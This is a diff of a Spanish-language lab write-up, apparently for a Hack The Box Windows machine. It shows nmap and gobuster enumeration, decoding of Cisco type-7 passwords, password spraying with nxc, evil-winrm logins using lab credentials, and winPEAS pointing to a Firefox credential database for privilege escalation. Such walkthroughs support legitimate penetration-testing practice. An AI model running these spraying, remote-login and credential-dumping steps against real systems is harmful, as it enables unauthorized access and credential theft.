@@ -26,7 +26,7 @@ mkdir -p {nmap,content,script,exploit}
 scan nmao ports
 
 ```bash
-sudo nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.129.96.157 -oG allPorts
+sudo nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.129.6.90 -oG allPorts
 ```
 
 port 443,80,135,5985,49669
@@ -36,7 +36,7 @@ port 443,80,135,5985,49669
 scan version de ports
 
 ```bash
-sudo nmap -sCV -p80,135,445,5985,49669 10.129.96.157 -oN targeted
+sudo nmap -sCV -p80,135,445,5985,49669 10.129.6.90 -oN targeted
 ```
 
 <figure><img src="../../../.gitbook/assets/image (1623).png" alt=""><figcaption></figcaption></figure>
@@ -50,7 +50,7 @@ hay un panel de login&#x20;
 vamos a hacer fuzing con archvios php
 
 ```bash
-gobuster dir -w `fzf-wordlists` -u http://10.129.96.157/ -x php -t 100
+gobuster dir -w `fzf-wordlists` -u http://10.129.6.90/ -x php -t 100
 ```
 
 <figure><img src="../../../.gitbook/assets/image (1629).png" alt=""><figcaption></figcaption></figure>
@@ -122,7 +122,7 @@ y esto da la contraseña : stealth1agent
 vemos que la conraseña es validad para el usuario hazard
 
 ```bash
-nxc smb 10.129.96.157 -u 'hazard' -p 'stealth1agent' --shares
+nxc smb 10.129.6.90 -u 'hazard' -p 'stealth1agent' --shares
 ```
 
 <figure><img src="../../../.gitbook/assets/image (1653).png" alt=""><figcaption></figcaption></figure>
@@ -130,5 +130,113 @@ nxc smb 10.129.96.157 -u 'hazard' -p 'stealth1agent' --shares
 nos conectamos con evil win rm&#x20;
 
 ```wasm
-evil-winrm -u "hazard" -p "stealth1agent" -i "10.129.96.157"
+evil-winrm -u "hazard" -p "stealth1agent" -i "10.129.6.90"
 ```
+
+pero no podemos porque no somos admin&#x20;
+
+<figure><img src="../../../.gitbook/assets/image (1655).png" alt=""><figcaption></figcaption></figure>
+
+vamos a enumerar todos los usuarios&#x20;
+
+{% code overflow="wrap" %}
+```bash
+netexec smb 10.129.6.90 -u "hazard" -p "stealth1agent" --rid-brute
+```
+{% endcode %}
+
+recuperamos los usuarios&#x20;
+
+* Hazard
+* Support
+* Chase
+* Jason
+
+vamos a crackear las otras dos contraseñas&#x20;
+
+```
+username rout3r password 7 0242114B0E143F015F5D1E161713
+username admin privilege 15 password 7 02375012182C1A1D751618034F36415408
+```
+
+si hacamos un busqueda en gogole cisco decrytpt password enpcntramos esta pagina&#x20;
+
+{% embed url="https://password7decrypt.com/" %}
+
+y nos decyrpt las 2 contraseñas
+
+* $uperP@ssword
+* Q4)sJu\Y8qz\*A3?d
+
+<figure><img src="../../../.gitbook/assets/image (1660).png" alt=""><figcaption></figcaption></figure>
+
+vamos a probar todos los usuarios users.txt
+
+{% code overflow="wrap" %}
+```bash
+Support
+Chase
+Jason
+```
+{% endcode %}
+
+passwords
+
+{% code overflow="wrap" %}
+```bash
+$uperP@ssword
+Q4)sJu\Y8qz*A3?d
+```
+{% endcode %}
+
+y probamso con nxc
+
+{% code overflow="wrap" %}
+```bash
+nxc smb 10.129.6.90 -u users.txt -p passwords.txt
+```
+{% endcode %}
+
+y pum vemos que el usuario chase tiene esta contraseña
+
+* Chase
+* Q4)sJu\Y8qz\*A3?d
+
+<figure><img src="../../../.gitbook/assets/image (1668).png" alt=""><figcaption></figcaption></figure>
+
+nos podemos conectar&#x20;
+
+{% code overflow="wrap" %}
+```bash
+evil-winrm -u 'Chase' -p 'Q4)sJu\Y8qz*A3?d' -i "10.129.6.90" 
+```
+{% endcode %}
+
+<figure><img src="../../../.gitbook/assets/image (1669).png" alt=""><figcaption></figcaption></figure>
+
+tenemos el user.txt
+
+<figure><img src="../../../.gitbook/assets/image (1673).png" alt=""><figcaption></figcaption></figure>
+
+### Privilege escalation
+
+si lanzamos winpeas
+
+{% embed url="https://github.com/peass-ng/PEASS-ng/tree/master" %}
+
+nos detecta pque podemso dump las creds de firefox&#x20;
+
+> Looking for Firefox DBs\
+> https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html#browsers-history\
+> Firefox credentials file exists at C:\Users\Chase\AppData\Roaming\Mozilla\Firefox\Profiles\77nc64t5.default\key4.db\
+> Run SharpWeb (https://github.com/djhohnstein/SharpWeb)
+
+<figure><img src="../../../.gitbook/assets/image (1679).png" alt=""><figcaption></figcaption></figure>
+
+y se encuentra en este path
+
+{% code overflow="wrap" %}
+```bash
+ C:\Users\Chase\AppData\Roaming\Mozilla\Firefox\Profiles\77nc64t5.default\key4.db
+```
+{% endcode %}
